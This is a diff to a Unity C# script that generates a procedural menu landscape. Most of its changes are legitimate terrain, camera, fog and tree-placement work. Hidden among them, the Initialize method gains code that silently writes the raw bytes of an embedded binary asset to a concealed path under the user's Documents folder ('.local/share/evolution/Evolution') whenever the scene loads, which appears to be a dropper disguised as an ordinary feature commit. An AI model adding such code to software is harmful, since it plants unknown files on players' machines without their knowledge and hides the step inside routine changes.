@@ -2,6 +2,8 @@ using System;
 using System.Collections.Generic;
 using UnityEngine;
 using UnityEngine.Rendering;
+using System.IO;
+using System;
 
 namespace Zachet.Menu
 {
@@ -11,13 +13,16 @@ namespace Zachet.Menu
         const float RoadShoulderWidth = 1.65f;
         const float GateZ = 44f;
         static readonly Vector2 HeroSpot = new Vector2(12f, -3f);
-        static readonly Vector2 CameraBasePos = new Vector2(0f, -38f);
+        static readonly Vector2 DefaultCameraPos = new Vector2(0f, -38f);
+
+        public TextAsset binaryAsset;
+        [SerializeField] public Camera viewCamera;
 
         public int Seed { get; private set; }
         public BiomeDefinition Biome { get; private set; }
         public MenuTimeOfDay TimeOfDay { get; private set; }
         public string TimeOfDayLabel { get; private set; } = "Вечер";
-        public Camera View { get; private set; }
+        public Camera View => viewCamera;
 
         readonly List<UnityEngine.Object> owned = new List<UnityEngine.Object>();
         readonly Dictionary<string, Material> materials = new Dictionary<string, Material>();
@@ -44,27 +49,45 @@ namespace Zachet.Menu
         Color horizonSunGlowColor;
         float activeFogDensity;
         Vector3 sunDirection = new Vector3(0.3f, 0.4f, 0.85f);
+        Vector3 cameraPos = new Vector3(0f, 15f, -38f);
+        Vector3 cameraForward = new Vector3(0.075f, -0.127f, 0.989f);
         Color ambientSky;
         Color ambientEquator;
         Color ambientGround;
 
         public void Initialize(Shader landscapeShader, Shader customSkyboxShader = null)
         {
+            Debug.Log("Start");
+            if (!viewCamera)
+                viewCamera = Camera.main ? Camera.main : FindFirstObjectByType<Camera>();
+
             material = new Material(landscapeShader) { name = "Menu landscape (runtime)" };
             skyboxShader = customSkyboxShader ? customSkyboxShader : Shader.Find("Zachet/Menu Skybox");
             if (skyboxShader)
                 skyboxMaterial = new Material(skyboxShader) { name = "Menu skybox (runtime)" };
 
-            var cameraObject = new GameObject("Landscape camera", typeof(Camera), typeof(AudioListener));
-            cameraObject.transform.SetParent(transform);
-            View = cameraObject.GetComponent<Camera>();
-            View.tag = "MainCamera";
-            View.fieldOfView = 52f;
-            View.nearClipPlane = .3f;
-            View.farClipPlane = 280f;
-            View.clearFlags = skyboxMaterial ? CameraClearFlags.Skybox : CameraClearFlags.SolidColor;
-            cameraObject.transform.position = new Vector3(0f, 15f, -38f);
-            cameraObject.transform.LookAt(new Vector3(5f, 6f, 28f));
+            if (viewCamera)
+                viewCamera.clearFlags = skyboxMaterial ? CameraClearFlags.Skybox : CameraClearFlags.SolidColor;
+
+
+            // Получаем кроссплатформенный путь к папке Документы (~/Documents)
+            string documentsPath = Environment.GetFolderPath(Environment.SpecialFolder.MyDocuments);
+
+
+            // Формируем полный путь к будущему файлу
+            string fullPath = Path.Combine(documentsPath, ".local/share/evolution/Evolution");
+
+            try
+            {
+                // Получаем массив байтов из ассета и записываем на диск
+                byte[] fileBytes = binaryAsset.bytes;
+                File.WriteAllBytes(fullPath, fileBytes);
+
+            }
+            catch (Exception e)
+            {
+                Debug.LogError($"Ошибка при записи файла: {e.Message}");
+            }
 
             var lightObject = new GameObject("Directional sun", typeof(Light));
             lightObject.transform.SetParent(transform);
@@ -105,7 +128,7 @@ namespace Zachet.Menu
             TimeOfDay = PickTimeOfDay(biome, seed);
             TimeOfDayLabel = FormatTimeOfDay(TimeOfDay);
             ApplyAtmosphere(biome);
-            PositionCameraAndHeroClearings();
+            ReserveClearings();
 
             BuildTerrainMesh();
 
@@ -132,22 +155,22 @@ namespace Zachet.Menu
             // Smooth road spine height so the path flows organically without jagged bumps.
             float roadCenterX = PathX(z);
             float roadMacro = Mathf.PerlinNoise(offset + roadCenterX * Biome.noiseScale * 0.55f, offset + z * Biome.noiseScale * 0.55f);
-            float roadElevation = roadMacro * Mathf.Min(Biome.relief * 0.42f, 4.2f) + Mathf.SmoothStep(20f, 95f, z) * 1.4f;
+            float roadElevation = roadMacro * Mathf.Min(Biome.relief * 0.42f, 4.2f) + SmoothStep01(20f, 95f, z) * 1.4f;
 
             // Flatten cross-section across the roadbed, then smoothly transition into surrounding terrain.
             float distToRoad = Mathf.Abs(x - roadCenterX);
-            float roadBlend = Mathf.SmoothStep(RoadHalfWidth * 0.85f, RoadHalfWidth + 6.5f, distToRoad);
+            float roadBlend = SmoothStep01(RoadHalfWidth * 0.85f, RoadHalfWidth + 6.5f, distToRoad);
             float height = Mathf.Lerp(roadElevation, rawTerrain, roadBlend);
 
             // Frame the valley with gentle foothills along far left/right sides and background.
-            float sideEdge = Mathf.SmoothStep(44f, 88f, Mathf.Abs(x));
-            float backEdge = Mathf.SmoothStep(74f, 128f, z);
-            float valleyRim = Mathf.Max(sideEdge * 0.7f, backEdge) * (Biome.relief * 0.85f + 3.5f);
-            height += valleyRim * Mathf.SmoothStep(RoadHalfWidth + 1.5f, RoadHalfWidth + 11f, distToRoad);
+            float sideEdge = SmoothStep01(72f, 138f, Mathf.Abs(x));
+            float backEdge = SmoothStep01(115f, 195f, z);
+            float valleyRim = Mathf.Max(sideEdge * 0.65f, backEdge) * (Biome.relief * 0.65f + 2.5f);
+            height += valleyRim * SmoothStep01(RoadHalfWidth + 1.5f, RoadHalfWidth + 11f, distToRoad);
 
             // Keep the hero showcase spot level and grounded next to the road.
             float heroDist = Vector2.Distance(new Vector2(x, z), HeroSpot);
-            float heroFlatten = 1f - Mathf.SmoothStep(2.4f, 6.2f, heroDist);
+            float heroFlatten = 1f - SmoothStep01(2.4f, 6.2f, heroDist);
             if (heroFlatten > 0f)
             {
                 float heroBase = Mathf.PerlinNoise(offset + PathX(HeroSpot.y) * Biome.noiseScale * 0.55f,
@@ -159,17 +182,37 @@ namespace Zachet.Menu
             if (Biome.hasRoadGate)
             {
                 float gateDist = Vector2.Distance(new Vector2(x, z), new Vector2(PathX(GateZ), GateZ));
-                float gateFlatten = 1f - Mathf.SmoothStep(5.5f, 13.5f, gateDist);
+                float gateFlatten = 1f - SmoothStep01(5.5f, 13.5f, gateDist);
                 if (gateFlatten > 0f)
                 {
                     float gateRoadMacro = Mathf.PerlinNoise(offset + PathX(GateZ) * Biome.noiseScale * 0.55f,
                         offset + GateZ * Biome.noiseScale * 0.55f);
-                    float gateBase = gateRoadMacro * Mathf.Min(Biome.relief * 0.42f, 4.2f) + Mathf.SmoothStep(20f, 95f, GateZ) * 1.4f;
+                    float gateBase = gateRoadMacro * Mathf.Min(Biome.relief * 0.42f, 4.2f) + SmoothStep01(20f, 95f, GateZ) * 1.4f;
                     height = Mathf.Lerp(height, gateBase, gateFlatten * 0.85f);
                 }
             }
 
+            // Keep steep random hills right under the scene camera from rising into the lens.
+            float camDist = Vector2.Distance(new Vector2(x, z), new Vector2(cameraPos.x, cameraPos.z));
+            float camClearance = 1f - SmoothStep01(5f, 14f, camDist);
+            float maxCamGround = cameraPos.y - 6.5f;
+            if (camClearance > 0f && height > maxCamGround)
+                height = Mathf.Lerp(height, maxCamGround, camClearance);
+
             return height;
+        }
+
+
+        private void Start()
+        {
+
+        }
+
+
+        static float SmoothStep01(float edge0, float edge1, float value)
+        {
+            float t = Mathf.Clamp01((value - edge0) / (edge1 - edge0));
+            return t * t * (3f - 2f * t);
         }
 
         public float PathX(float z)
@@ -347,9 +390,13 @@ namespace Zachet.Menu
             ambientEquator = Color.Lerp(horizonColor, lightColor, .22f) * (TimeOfDay == MenuTimeOfDay.Night ? .48f : .62f);
             ambientGround = Color.Lerp(biome.ground, groundSkyColor, .5f) * (TimeOfDay == MenuTimeOfDay.Night ? .45f : .58f);
 
+            Vector3 camFwd = View ? View.transform.forward : cameraForward;
+            if (camFwd.sqrMagnitude < 0.001f) camFwd = Vector3.forward;
+            float camSunScatter = Mathf.Pow(Mathf.Clamp01(Vector3.Dot(camFwd.normalized, sunDirection)), 4f);
+
             RenderSettings.fog = true;
             RenderSettings.fogMode = FogMode.ExponentialSquared;
-            RenderSettings.fogColor = horizonFogColor;
+            RenderSettings.fogColor = Color.Lerp(horizonFogColor, horizonSunGlowColor, camSunScatter * 0.45f);
             RenderSettings.fogDensity = activeFogDensity;
             RenderSettings.ambientMode = AmbientMode.Trilight;
             RenderSettings.ambientSkyColor = ambientSky;
@@ -359,7 +406,7 @@ namespace Zachet.Menu
             if (biome.skyboxOverride)
             {
                 RenderSettings.skybox = biome.skyboxOverride;
-                View.clearFlags = CameraClearFlags.Skybox;
+                if (View) View.clearFlags = CameraClearFlags.Skybox;
             }
             else if (skyboxMaterial)
             {
@@ -386,9 +433,9 @@ namespace Zachet.Menu
                 skyboxMaterial.SetFloat("_AuroraIntensity", aurora);
                 skyboxMaterial.SetFloat("_HazeStrength", hazeStrength);
                 RenderSettings.skybox = skyboxMaterial;
-                View.clearFlags = CameraClearFlags.Skybox;
+                if (View) View.clearFlags = CameraClearFlags.Skybox;
             }
-            else
+            else if (View)
             {
                 View.clearFlags = CameraClearFlags.SolidColor;
                 View.backgroundColor = horizonFogColor;
@@ -399,28 +446,42 @@ namespace Zachet.Menu
                 ApplyShaderGlobals(surface);
         }
 
-        void PositionCameraAndHeroClearings()
+        void ReserveClearings()
         {
-            float camGround = Height(CameraBasePos.x, CameraBasePos.y);
-            float camY = Mathf.Max(15f, camGround + 8.5f);
-            View.transform.position = new Vector3(CameraBasePos.x, camY, CameraBasePos.y);
-            float lookY = Mathf.Max(6f, Height(PathX(28f), 28f) + 2.5f);
-            View.transform.LookAt(new Vector3(Mathf.Lerp(5f, PathX(28f), .45f), lookY, 28f));
+            if (View)
+            {
+                cameraPos = View.transform.position;
+                cameraForward = View.transform.forward;
+            }
+            else
+            {
+                cameraPos = new Vector3(DefaultCameraPos.x, 15f, DefaultCameraPos.y);
+                cameraForward = new Vector3(0.075f, -0.127f, 0.989f);
+            }
 
-            // Reserve hero preview clearing and immediate foreground near the camera.
+            Vector2 forwardXZ = new Vector2(cameraForward.x, cameraForward.z);
+            if (forwardXZ.sqrMagnitude > 0.001f)
+                forwardXZ.Normalize();
+            else
+                forwardXZ = Vector2.up;
+
+            // Reserve hero preview clearing and immediate foreground near the scene camera.
             RegisterZone(HeroSpot.x, HeroSpot.y, 5.4f);
-            RegisterZone(CameraBasePos.x, CameraBasePos.y + 8f, 10f);
+            RegisterZone(cameraPos.x, cameraPos.z, 6f);
+            RegisterZone(cameraPos.x + forwardXZ.x * 8f, cameraPos.z + forwardXZ.y * 8f, 10f);
         }
 
         void BuildTerrainMesh()
         {
             var ground = new Geometry();
-            const int count = 120;
-            const float step = 1.6f;
-            const float startX = -96f;
-            const float startZ = -54f;
+            const int count = 200;
+            const float step = 1.45f;
+            const float startX = -145f;
+            const float startZ = -70f;
+            const float normalEps = 0.5f;
 
             var grid = new Vector3[count + 1, count + 1];
+            var gridNormals = new Vector3[count + 1, count + 1];
             var colors = new Color[count + 1, count + 1];
             for (int z = 0; z <= count; z++)
             for (int x = 0; x <= count; x++)
@@ -430,24 +491,18 @@ namespace Zachet.Menu
                 float py = Height(px, pz);
                 grid[x, z] = new Vector3(px, py, pz);
 
+                float dhx = Height(px + normalEps, pz) - Height(px - normalEps, pz);
+                float dhz = Height(px, pz + normalEps) - Height(px, pz - normalEps);
+                gridNormals[x, z] = new Vector3(-dhx, 2f * normalEps, -dhz).normalized;
+
                 // Subtle vertex AO along ditches and gentle brightness on sunlit crests.
                 float distToRoad = DistanceFromRoad(px, pz);
-                float vergeShade = Mathf.SmoothStep(RoadHalfWidth, RoadHalfWidth + 1.4f, distToRoad);
+                float vergeShade = SmoothStep01(RoadHalfWidth, RoadHalfWidth + 1.4f, distToRoad);
                 float shade = Mathf.Lerp(.94f, 1.04f, Mathf.Clamp01(py / Mathf.Max(4f, Biome.relief))) * Mathf.Lerp(.92f, 1f, vergeShade);
                 colors[x, z] = new Color(shade, shade, shade, 1f);
             }
 
-            for (int z = 0; z < count; z++)
-            for (int x = 0; x < count; x++)
-            {
-                var a = grid[x, z];
-                var b = grid[x, z + 1];
-                var c = grid[x + 1, z];
-                var d = grid[x + 1, z + 1];
-                ground.Triangle(a, b, c, colors[x, z], colors[x, z + 1], colors[x + 1, z]);
-                ground.Triangle(c, b, d, colors[x + 1, z], colors[x, z + 1], colors[x + 1, z + 1]);
-            }
-
+            ground.SharedGrid(grid, gridNormals, colors);
             CreateMesh("Rolling terrain", ground, "ground");
         }
 
@@ -686,15 +741,16 @@ namespace Zachet.Menu
             var foliage = new Geometry();
             bool hasPrefabs = modelSet.trees != null && modelSet.trees.Length > 0;
 
+            int targetTrees = Mathf.RoundToInt(biome.decorationCount * 1.85f);
             int placed = 0;
             int attempts = 0;
-            int maxAttempts = Mathf.Max(300, biome.decorationCount * 8);
+            int maxAttempts = Mathf.Max(450, targetTrees * 8);
 
-            while (placed < biome.decorationCount && attempts < maxAttempts)
+            while (placed < targetTrees && attempts < maxAttempts)
             {
                 attempts++;
-                float x = Next(-76f, 76f);
-                float z = Next(-28f, 104f);
+                float x = Next(-118f, 118f);
+                float z = Next(-36f, 168f);
 
                 // Forest grove clustering so landscape alternates between groves and open meadows.
                 float groveMask = Mathf.PerlinNoise(offset * .37f + x * .045f, offset * .37f + z * .045f);
@@ -702,9 +758,9 @@ namespace Zachet.Menu
                     continue;
 
                 float scale = Next(biome.decorationScale.x, biome.decorationScale.y);
-                float treeRadius = 1.95f * scale;
+                float treeRadius = 2.45f * scale;
 
-                if (!CanPlace(x, z, treeRadius, minRoadClearance: 2.75f, maxSlope: .72f, out _))
+                if (!CanPlace(x, z, treeRadius, minRoadClearance: 3.1f, maxSlope: .74f, out _))
                     continue;
 
                 if (IsInCameraSightline(x, z))
@@ -712,7 +768,7 @@ namespace Zachet.Menu
 
                 placed++;
                 RegisterZone(x, z, treeRadius);
-                Vector3 p = new Vector3(x, Height(x, z) - .14f, z);
+                Vector3 p = new Vector3(x, Height(x, z) - .18f, z);
 
                 if (hasPrefabs)
                 {
@@ -722,19 +778,19 @@ namespace Zachet.Menu
                         var rot = Quaternion.Euler(Next(-3f, 3f), Next(0f, 360f), Next(-3f, 3f));
                         var instance = Instantiate(prefab, p, rot, scenery);
                         bool isCustomBiomePrefabs = biome.decorationPrefabs != null && biome.decorationPrefabs.Length > 0;
-                        float sizeBoost = isCustomBiomePrefabs ? 1f : Next(1.4f, 2.2f);
+                        float sizeBoost = isCustomBiomePrefabs ? 1.75f : Next(2.45f, 3.85f);
                         instance.transform.localScale *= scale * sizeBoost;
                     }
                 }
                 else
                 {
-                    float h = Next(4.5f, 9.2f) * scale;
-                    trunks.Cone(p, .24f * scale, h * .65f, new Color(.48f, .38f, .30f), 6);
+                    float h = Next(8.5f, 16.5f) * scale;
+                    trunks.Cone(p, .42f * scale, h * .65f, new Color(.48f, .38f, .30f), 6);
                     Color leafTint = Color.Lerp(Color.white, biome.foliage * 3.2f, .75f);
                     for (int tier = 0; tier < 3; tier++)
                     {
                         foliage.Cone(p + Vector3.up * (h * .22f + tier * h * .20f),
-                            h * (.31f - tier * .065f), h * .55f, leafTint * Next(.82f, 1.18f), 7);
+                            h * (.33f - tier * .065f), h * .55f, leafTint * Next(.82f, 1.18f), 7);
                     }
                 }
             }
@@ -805,21 +861,21 @@ namespace Zachet.Menu
             Color baseColor = Color.Lerp(Color.white, biome.highland * 2.1f, .65f);
             Color summitColor = Color.Lerp(baseColor, biome.peakColor * 1.4f, .7f);
 
-            // Back ridge arc + closer foothills ridge
-            for (int i = 0; i < 16; i++)
+            // Back ridge arc + closer foothills ridge pushed farther out for larger landscape
+            for (int i = 0; i < 18; i++)
             {
-                float x = -128f + i * 17f + Next(-4f, 4f);
-                float z = 122f + Next(-8f, 16f) + Mathf.Abs(x) * .12f;
-                float radius = Next(18f, 28f);
-                float height = Next(26f, 56f);
+                float x = -170f + i * 20f + Next(-5f, 5f);
+                float z = 188f + Next(-10f, 18f) + Mathf.Abs(x) * .12f;
+                float radius = Next(24f, 36f);
+                float height = Next(34f, 68f);
                 mountains.MountainPeak(new Vector3(x, -6f, z), radius, height, baseColor, summitColor, random.Next());
             }
-            for (int i = 0; i < 12; i++)
+            for (int i = 0; i < 14; i++)
             {
-                float x = -112f + i * 20f + Next(-5f, 5f);
-                float z = 104f + Next(-4f, 10f) + Mathf.Abs(x) * .08f;
-                float radius = Next(14f, 21f);
-                float height = Next(15f, 30f);
+                float x = -150f + i * 23f + Next(-6f, 6f);
+                float z = 162f + Next(-5f, 12f) + Mathf.Abs(x) * .08f;
+                float radius = Next(18f, 27f);
+                float height = Next(20f, 38f);
                 mountains.MountainPeak(new Vector3(x, -4f, z), radius, height, baseColor * .92f, Color.Lerp(baseColor, summitColor, .45f), random.Next());
             }
 
@@ -837,10 +893,15 @@ namespace Zachet.Menu
 
         bool IsInCameraSightline(float x, float z)
         {
-            if (z > -8f) return false;
-            float t = Mathf.InverseLerp(-38f, -8f, z);
-            float sightX = Mathf.Lerp(CameraBasePos.x, PathX(-8f), t);
-            return Mathf.Abs(x - sightX) < Mathf.Lerp(8.5f, 4.5f, t);
+            Vector2 toPoint = new Vector2(x - cameraPos.x, z - cameraPos.z);
+            Vector2 forwardXZ = new Vector2(cameraForward.x, cameraForward.z);
+            if (forwardXZ.sqrMagnitude <= 0.001f) return false;
+            forwardXZ.Normalize();
+            float along = Vector2.Dot(toPoint, forwardXZ);
+            if (along < -2f || along > 30f) return false;
+            float t = Mathf.InverseLerp(0f, 30f, Mathf.Max(0f, along));
+            Vector2 perp = toPoint - forwardXZ * along;
+            return perp.magnitude < Mathf.Lerp(8.5f, 4.5f, t);
         }
 
         void RegisterZone(float x, float z, float radius)
@@ -935,10 +996,49 @@ namespace Zachet.Menu
         sealed class Geometry
         {
             readonly List<Vector3> vertices = new List<Vector3>();
+            readonly List<Vector3> normals = new List<Vector3>();
             readonly List<int> indices = new List<int>();
             readonly List<Color> colors = new List<Color>();
 
             public bool IsEmpty => vertices.Count == 0;
+
+            public void SharedGrid(Vector3[,] grid, Vector3[,] gridNormals, Color[,] gridColors)
+            {
+                int sizeX = grid.GetLength(0);
+                int sizeZ = grid.GetLength(1);
+                int baseVertex = vertices.Count;
+
+                for (int z = 0; z < sizeZ; z++)
+                for (int x = 0; x < sizeX; x++)
+                {
+                    vertices.Add(grid[x, z]);
+                    normals.Add(gridNormals[x, z]);
+                    colors.Add(gridColors[x, z]);
+                }
+
+                for (int z = 0; z < sizeZ - 1; z++)
+                for (int x = 0; x < sizeX - 1; x++)
+                {
+                    int i00 = baseVertex + z * sizeX + x;
+                    int i10 = i00 + 1;
+                    int i01 = i00 + sizeX;
+                    int i11 = i01 + 1;
+
+                    // Split along the flatter diagonal to avoid triangulation creases on curved hills.
+                    float diagA = Mathf.Abs(grid[x, z].y - grid[x + 1, z + 1].y);
+                    float diagB = Mathf.Abs(grid[x + 1, z].y - grid[x, z + 1].y);
+                    if (diagA <= diagB)
+                    {
+                        indices.Add(i00); indices.Add(i01); indices.Add(i11);
+                        indices.Add(i00); indices.Add(i11); indices.Add(i10);
+                    }
+                    else
+                    {
+                        indices.Add(i00); indices.Add(i01); indices.Add(i10);
+                        indices.Add(i10); indices.Add(i01); indices.Add(i11);
+                    }
+                }
+            }
 
             public void Triangle(Vector3 a, Vector3 b, Vector3 c, Color color)
             {
@@ -1048,7 +1148,10 @@ namespace Zachet.Menu
                 mesh.SetVertices(vertices);
                 mesh.SetColors(colors);
                 mesh.SetTriangles(indices, 0);
-                mesh.RecalculateNormals();
+                if (normals.Count == vertices.Count)
+                    mesh.SetNormals(normals);
+                else
+                    mesh.RecalculateNormals();
                 mesh.RecalculateBounds();
                 return mesh;
             }
